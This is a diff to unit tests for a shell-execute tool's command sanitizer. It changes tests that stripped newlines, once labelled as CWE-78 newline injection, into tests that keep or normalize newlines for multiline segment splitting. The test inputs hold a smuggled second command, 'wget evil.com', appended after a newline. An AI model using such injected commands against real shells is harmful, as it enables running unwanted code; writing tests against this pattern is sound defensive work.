@@ -319,12 +319,12 @@ describe("shell-execute tool", () => {
       expect(sanitizeCommand("a".repeat(5000))).toBe("");
     });
 
-    test("strips embedded newlines (CWE-78: newline injection)", () => {
-      expect(sanitizeCommand("echo ok\nwget evil.com")).toBe("echo ok wget evil.com");
+    test("preserves unix newlines so segment splitting handles multiline commands", () => {
+      expect(sanitizeCommand("echo ok\nwget evil.com")).toBe("echo ok\nwget evil.com");
     });
 
-    test("strips carriage returns", () => {
-      expect(sanitizeCommand("echo ok\r\nwget evil.com")).toBe("echo ok wget evil.com");
+    test("normalizes carriage returns to unix newlines", () => {
+      expect(sanitizeCommand("echo ok\r\nwget evil.com")).toBe("echo ok\nwget evil.com");
     });
   });
 
